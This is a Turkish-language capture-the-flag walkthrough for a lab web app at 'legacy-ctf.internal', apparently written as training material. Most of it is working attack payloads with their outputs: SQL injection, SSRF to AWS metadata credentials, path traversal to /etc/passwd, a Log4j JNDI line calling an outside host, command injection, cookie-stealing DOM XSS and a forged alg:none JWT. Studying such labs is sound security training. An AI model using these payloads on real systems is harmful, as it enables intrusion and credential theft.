@@ -1,0 +1,226 @@
+Legacy Corp adlı bir şirketin eski bir web uygulamasını test ediyorsun. Şirket iç dokümantasyonda güvenlik önlemlerinden bahsediliyor ama gerçek uygulama çok farklı.
+
+Giriş: Sana yalnızca bir URL veriliyor: http://legacy-ctf.internal:5000
+
+Aşama 1: Keşif
+Ana sayfada bir login paneli var:
+
+html
+
+
+
+<form action="/login" method="POST">
+  Kullanıcı Adı: <input name="username">
+  Parola: <input name="password" type="password">
+  <button>Giriş</button>
+</form>
+Sayfanın altında bir link: "Geliştirici Notları"
+
+Tıkladığında karşına şu metin çıkıyor:
+
+
+
+
+== GELİŞTİRİCİ NOTLARI ==
+- SQL sorguları için prepared statement KULLANILMIYOR (aceleydi)
+- Debug modu: ?debug=true (sadece localhost)
+- URL fetch servisi /fetch adresinde
+- Kullanıcı: admin / Parola: blabla234
+Bu dokümantasyon kasıtlı olarak yanıltıcı.
+
+Aşama 2: Sinyal Toplama
+Sinyal 1 — SQLi Denemesi
+
+admin'-- ile giriş dene. Parola sorulmuyor ama hata da dönmüyor, sayfa boş.
+
+admin' OR 1=1-- dene. Yine boş.
+
+admin' UNION SELECT 1,2,3-- dene. Cevap: 500 Internal Server Error.
+
+Sinyal 2 — Debug Modu
+
+?debug=true ekle. Sayfada bir hata mesajı görünüyor:
+
+
+
+
+Database Error: near "UNION": syntax error
+Demek ki UNION çalışıyor ama sütun sayısı yanlış. Sütun sayısını dene:
+
+admin' ORDER BY 1-- → 200 admin' ORDER BY 2-- → 200 admin' ORDER BY 3-- → 200 admin' ORDER BY 4-- → hata
+
+Sütun sayısı: 3
+
+Sinyal 3 — Time-based Blind
+
+admin' AND SLEEP(3)-- → 3 saniye gecikme. Blind SQLi doğrulandı.
+
+Sinyal 4 — SSRF Denemesi
+
+/fetch?url=http://127.0.0.1:5000/ dene. Sayfanın HTML'i dönüyor. SSRF var.
+
+/fetch?url=http://169.254.169.254/latest/meta-data/ dene:
+
+
+
+
+{
+  "role": "CTF-ROLE",
+  "credentials": {
+    "AccessKeyId": "ASIA...",
+    "SecretAccessKey": "..."
+  }
+}
+AWS metadata'ye eriştin.
+
+Sinyal 5 — Path Traversal
+
+Başka bir endpoint: /files?name=notlar.txt
+
+/files?name=../../../etc/passwd dene:
+
+
+
+
+root:x:0:0:root:/root:/bin/bash
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+ctf-user:x:1000:1000:,,,:/home/ctf-user:/bin/bash
+Sinyal 6 — Log4j Log Kaydı
+
+Bir de /search?q=test endpoint'i var. User-Agent header'ında Log4j testi:
+
+
+
+
+User-Agent: ${jndi:ldap://kendi-sunucun.com/test}
+Kendi listener'ında callback görüyorsun. Log4j zafiyeti doğrulandı.
+
+Ayrıca:
+
+
+
+
+User-Agent: ${env:HOME}
+Log kaydında /root yazdığını görüyorsun. JNDI lookup çalışıyor.
+
+Sinyal 7 — Command Injection
+
+/ping?ip=127.0.0.1 endpoint'i var.
+
+/ping?ip=127.0.0.1;id dene:
+
+
+
+
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+Komut enjeksiyonu doğrulandı.
+
+Sinyal 8 — XSS (DOM-based)
+
+Ana sayfada bir URL parametresi: ?msg=
+
+?msg=<script>alert(1)</script> dene. Kaynak kodda &lt;script&gt; şeklinde encode edilmiş.
+
+Ancak sayfanın JavaScript'ini incele:
+
+javascript
+
+
+
+const hash = window.location.hash;
+document.getElementById('message').innerHTML = hash;
+#<img src=x onerror=alert(document.cookie)> dene. Alert çalıştı.
+
+DOM-based XSS doğrulandı.
+
+Sinyal 9 — JWT Auth Bypass
+
+Ana sayfadaki çerezleri incele:
+
+
+
+
+Cookie: session=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6Imd1ZXN0Iiwicm9sZSI6InVzZXIifQ.
+Base64 decode et: {"alg":"none","typ":"JWT"} ve {"username":"guest","role":"user"}
+
+username değerini admin, role değerini admin yap:
+
+
+
+
+session=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImFkbWluIiwicm9sZSI6ImFkbWluIn0.
+Sayfayı yenile. Artık admin paneline erişimin var.
+
+Aşama 3: Zincirleme — Bayrağa Ulaşmak
+Admin panelinde bir buton var: "Veritabanını Yedekle"
+
+Tıkla. İstek şu şekilde:
+
+
+
+
+POST /admin/backup
+Host: legacy-ctf.internal:5000
+Cookie: session=<admin-jwt>
+Cevap: Backup başlatıldı. Tahmini süre: 10 saniye
+
+10 saniye sonra:
+
+/admin/backup/download ile dosyayı indir.
+
+Dosya içinde:
+
+
+
+
+# Database Backup - Legacy Corp
+# Tarih: 2026-07-15
+
+INSERT INTO users VALUES (1, 'admin', 'flag{b4ckup_l0g4j_ssrf_rc3_ch41n}');
+INSERT INTO users VALUES (2, 'guest', 'guest123');
+Bayrak: flag{b4ckup_l0g4j_ssrf_rc3_ch41n}
+
+Çözüm Yolu (Özet)
+Login SQLi → debug ile hata ayıklama → sütun sayısı keşfi
+SSRF → AWS metadata → IAM credential
+Path Traversal → /etc/passwd okuma (kullanıcı bilgisi)
+Log4j → JNDI lookup doğrulaması
+Command Injection → ping;id ile RCE doğrulaması
+DOM XSS → location.hash ile alert çalıştırma
+JWT none → admin yetkisi yükseltme
+Admin panel → backup al → flag'i oku
+Sinyal - Saldırı Tablosu
+
+
+Sinyal	Kaynak	Mekanizma	Saldırı Sınıfı	Güven
+SQ_QUOTE	'--, OR 1=1	parser_manipulation	SQLi	0.95
+DEBUG_ERROR	debug=true, hata mesajı	information_disclosure	Blind SQLi	0.90
+TIMING_DIFF	SLEEP(3) → 3sn	timing_side_channel	Blind SQLi	0.95
+INTERNAL_IP	127.0.0.1 cevap verdi	internal_network_access	SSRF	0.90
+METADATA_ENDPOINT	/latest/meta-data/	cloud_metadata_access	SSRF	0.95
+PT_DOTDOT	../../../etc/passwd	path_normalization_failure	Path Traversal	0.95
+JNDI_LOOKUP	${jndi:ldap://...}	jndi_injection	Log4j	0.95
+ENV_LOOKUP	${env:HOME} → /root	jndi_injection	Log4j	0.90
+CMD_INJECTION	;id → uid=33	shell_metachar	Command Injection	0.95
+DOM_SINK	innerHTML assignment	dom_xss	XSS	0.90
+HASH_SOURCE	location.hash kullanımı	dom_xss	XSS	0.85
+ALG_NONE	alg:none JWT	auth_validation_failure	Auth Bypass	0.95
+ROLE_ESCALATION	role:user→admin	auth_validation_failure	Auth Bypass	0.90
+Nedensellik Zinciri (Causal Chain)
+
+
+
+Dokümantasyon (yanıltıcı)
+    → debug=true (gerçek hata)
+        → SQLi (sütun sayısı 3)
+            → Blind SQLi doğrulandı
+        → SSRF (metadata)
+            → IAM credential
+                → Command Injection (RCE)
+                    → Log4j (JNDI callback)
+        → Path Traversal (passwd)
+        → JWT none (admin yetkisi)
+            → Admin panel
+                → Backup al
+                    → FLAG
